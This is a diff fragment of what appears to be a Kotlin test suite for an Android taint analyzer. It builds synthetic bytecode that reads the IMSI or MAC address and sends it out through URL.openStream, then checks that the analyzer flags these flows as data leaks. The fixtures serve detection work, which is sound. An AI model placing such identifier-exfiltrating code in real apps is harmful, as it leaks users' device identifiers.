+                            ImmutableInstruction22x(Opcode.MOVE_OBJECT_FROM16, 1, 19),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 1, 0, 0, 0, 0, getOutStream),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 3),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 16, ImmutableTypeReference("Ljava/io/DataOutputStream;")),
+                            ImmutableInstruction22x(Opcode.MOVE_OBJECT_FROM16, 0, 16),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 0, 3, 0, 0, 0, dosInit),
+                            ImmutableInstruction22x(Opcode.MOVE_OBJECT_FROM16, 4, 16),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 2, 4, 2, 0, 0, 0, dosWriteUtf),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                )
+            )
+        )
+
+        val findings = runDeepAnalyzer(buildDexClasses(helperCls, recvCls))
+        assertThat(findings.map { "${it.sourceMethod}:${it.category}" }.distinct()).containsExactly(
+            "sendHighRegAliasForm:SENSITIVE_DATA_LEAK",
+            "uploadFieldList:SENSITIVE_DATA_LEAK",
+            "sendViaHighRegDataOutputStream:SENSITIVE_DATA_LEAK"
+        )
+    }
+
+    @Test
+    fun `LocalHeapTaintEngine escapes Thread subclass receiver fields on Thread start and tracks Map entrySet with key sensitivity`() {
+        val threadInit = ImmutableMethodReference("Ljava/lang/Thread;", "<init>", emptyList(), "V")
+        val threadStart = ImmutableMethodReference("Ljava/lang/Thread;", "start", emptyList(), "V")
+        val getSubId = ImmutableMethodReference("Landroid/telephony/TelephonyManager;", "getSubscriberId", emptyList(), "Ljava/lang/String;")
+        val getMac = ImmutableMethodReference("Landroid/net/wifi/WifiInfo;", "getMacAddress", emptyList(), "Ljava/lang/String;")
+        val urlInit = ImmutableMethodReference("Ljava/net/URL;", "<init>", listOf("Ljava/lang/String;"), "V")
+        val urlOpenStream = ImmutableMethodReference("Ljava/net/URL;", "openStream", emptyList(), "Ljava/io/InputStream;")
+        val mapInit = ImmutableMethodReference("Ljava/util/HashMap;", "<init>", emptyList(), "V")
+        val mapPut = ImmutableMethodReference("Ljava/util/Map;", "put", listOf("Ljava/lang/Object;", "Ljava/lang/Object;"), "Ljava/lang/Object;")
+        val mapGet = ImmutableMethodReference("Ljava/util/Map;", "get", listOf("Ljava/lang/Object;"), "Ljava/lang/Object;")
+        val mapEntrySet = ImmutableMethodReference("Ljava/util/Map;", "entrySet", emptyList(), "Ljava/util/Set;")
+        val setIter = ImmutableMethodReference("Ljava/util/Set;", "iterator", emptyList(), "Ljava/util/Iterator;")
+        val iterNext = ImmutableMethodReference("Ljava/util/Iterator;", "next", emptyList(), "Ljava/lang/Object;")
+        val entryGetVal = ImmutableMethodReference("Ljava/util/Map\$Entry;", "getValue", emptyList(), "Ljava/lang/Object;")
+
+        val imsiField = ImmutableFieldReference("Lcom/test/ExfilThread;", "val\$imsi", "Ljava/lang/String;")
+        val exfilThreadInit = ImmutableMethodReference("Lcom/test/ExfilThread;", "<init>", listOf("Ljava/lang/String;"), "V")
+
+        val threadCls = ImmutableClassDef(
+            "Lcom/test/ExfilThread;", AccessFlags.PUBLIC.value, "Ljava/lang/Thread;", null, null, null,
+            listOf(ImmutableField("Lcom/test/ExfilThread;", "val\$imsi", "Ljava/lang/String;", AccessFlags.FINAL.value, null, null, null)),
+            listOf(
+                ImmutableMethod(
+                    "Lcom/test/ExfilThread;", "<init>",
+                    listOf(ImmutableMethodParameter("Ljava/lang/String;", null, null)),
+                    "V", AccessFlags.PUBLIC.value or AccessFlags.CONSTRUCTOR.value, null, null,
+                    ImmutableMethodImplementation(
+                        2, // v0=this, v1=imsi
+                        listOf(
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 0, 0, 0, 0, 0, threadInit),
+                            ImmutableInstruction22c(Opcode.IPUT_OBJECT, 1, 0, imsiField),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                ),
+                ImmutableMethod(
+                    "Lcom/test/ExfilThread;", "run", emptyList(), "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        3, // v0, v1 locals, v2=this
+                        listOf(
+                            ImmutableInstruction22c(Opcode.IGET_OBJECT, 0, 2, imsiField),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 1, ImmutableTypeReference("Ljava/net/URL;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 1, 0, 0, 0, 0, urlInit),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 1, 0, 0, 0, 0, urlOpenStream),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                )
+            )
+        )
+
+        val actCls = ImmutableClassDef(
+            "Lcom/test/ThreadAndMapAct;", AccessFlags.PUBLIC.value, "Landroid/app/Activity;", null, null, null, null,
+            listOf(
+                // 1. new ExfilThread(tm.getSubscriberId()).start() via Ljava/lang/Thread;->start()V
+                ImmutableMethod(
+                    "Lcom/test/ThreadAndMapAct;", "launchExfilThread",
+                    listOf(ImmutableMethodParameter("Landroid/telephony/TelephonyManager;", null, null)),
+                    "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        4, // v0, v1 locals, v2=this, v3=tm
+                        listOf(
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 3, 0, 0, 0, 0, getSubId),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 0),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 1, ImmutableTypeReference("Lcom/test/ExfilThread;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 1, 0, 0, 0, 0, exfilThreadInit),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 1, 0, 0, 0, 0, threadStart),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                ),
+                // 2. WifiInfo.getMacAddress() -> map.put("mac", mac) -> map.entrySet().iterator().next().getValue() -> URL.openStream()
+                ImmutableMethod(
+                    "Lcom/test/ThreadAndMapAct;", "exfilViaMapEntrySet",
+                    listOf(ImmutableMethodParameter("Landroid/net/wifi/WifiInfo;", null, null)),
+                    "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        6, // v0..v3 locals, v4=this, v5=wifi
+                        listOf(
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 5, 0, 0, 0, 0, getMac),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 0),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 1, ImmutableTypeReference("Ljava/util/HashMap;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 1, 0, 0, 0, 0, mapInit),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 2, ImmutableStringReference("mac")),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 3, 1, 2, 0, 0, 0, mapPut),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 1, 1, 0, 0, 0, 0, mapEntrySet),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 2),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 1, 2, 0, 0, 0, 0, setIter),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 2),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 1, 2, 0, 0, 0, 0, iterNext),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 2),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 1, 2, 0, 0, 0, 0, entryGetVal),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 2),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 3, ImmutableTypeReference("Ljava/net/URL;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 3, 2, 0, 0, 0, urlInit),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 3, 0, 0, 0, 0, urlOpenStream),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                ),
+                // 3. Negative precision check: map.put("mac", mac); map.put("safe", "https://ok.test"); map.get("safe") -> CLEAN
+                ImmutableMethod(
+                    "Lcom/test/ThreadAndMapAct;", "safeMapKey",
+                    listOf(ImmutableMethodParameter("Landroid/net/wifi/WifiInfo;", null, null)),
+                    "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        6, // v0..v3 locals, v4=this, v5=wifi
+                        listOf(
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 5, 0, 0, 0, 0, getMac),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 0),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 1, ImmutableTypeReference("Ljava/util/HashMap;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 1, 0, 0, 0, 0, mapInit),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 2, ImmutableStringReference("mac")),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 3, 1, 2, 0, 0, 0, mapPut),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 2, ImmutableStringReference("safe")),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 3, ImmutableStringReference("https://ok.test")),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 3, 1, 2, 3, 0, 0, mapPut),
+                            ImmutableInstruction35c(Opcode.INVOKE_INTERFACE, 2, 1, 2, 0, 0, 0, mapGet),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 2),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 3, ImmutableTypeReference("Ljava/net/URL;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 3, 2, 0, 0, 0, urlInit),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 3, 0, 0, 0, 0, urlOpenStream),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                )
+            )
+        )
+
+        val findings = runDeepAnalyzer(buildDexClasses(threadCls, actCls))
+        assertThat(findings.map { "${it.sourceClass}:${it.sourceMethod}:${it.category}" }.distinct()).containsExactly(
+            "Lcom/test/ExfilThread;:run:SENSITIVE_DATA_LEAK",
+            "Lcom/test/ThreadAndMapAct;:exfilViaMapEntrySet:SENSITIVE_DATA_LEAK"
+        )
     }
 
     // ==================== Synthetic resources.arsc builder ====================
